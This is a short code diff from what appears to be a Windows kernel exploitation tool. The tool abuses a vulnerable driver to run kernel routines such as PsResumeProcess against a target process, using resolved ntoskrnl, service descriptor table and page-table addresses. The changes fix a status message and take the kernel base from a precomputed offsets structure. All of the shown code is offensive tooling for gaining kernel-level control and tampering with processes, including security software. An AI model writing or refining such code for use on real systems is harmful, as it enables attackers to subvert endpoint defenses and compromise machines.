@@ -21,7 +21,7 @@ void UnfreezeProcess(VulnerableDriver& driver, UINT64 pid, const kerneloffsets& 
     NTSTATUS status = ExecuteKernelFunction(driver, target_eprocess, 0, 0, 0, offsets.PsResumeProcess, offsets);
 
     if (status == 0x00000000) {
-        printf("[+] succeded in freezing. \n");
+        printf("[+] succeded in resuming. \n");
     }
     else {
         printf("[-] Failed. ntstatus: 0x%08X\n", status);
@@ -55,7 +55,7 @@ fffff806`d13276de c3              ret*/
 }
 
 UINT64 getbase(VulnerableDriver& driver, const kerneloffsets& offsets) {
-    UINT64 ntobase = getntoskrnlbase(driver, offsets);
+    UINT64 ntobase = offsets.NTOSKRNLbase;
 
     UINT64 miGetPteAddr = ntobase + offsets.MiGetPteAddress;
 
@@ -67,7 +67,7 @@ UINT64 getbase(VulnerableDriver& driver, const kerneloffsets& offsets) {
 }
 
 NTSTATUS ExecuteKernelFunction(VulnerableDriver& driver, UINT64 arg1, UINT64 arg2, UINT64 arg3, UINT64 arg4, UINT64 target_function_rva, const kerneloffsets& offsets) {
-    UINT64 ntobase = getntoskrnlbase(driver, offsets);
+    UINT64 ntobase = offsets.NTOSKRNLbase;
     UINT64 kesdt = ntobase + offsets.KeServiceDescriptorTable;
     UINT64 ptebase = getbase(driver, offsets);
 
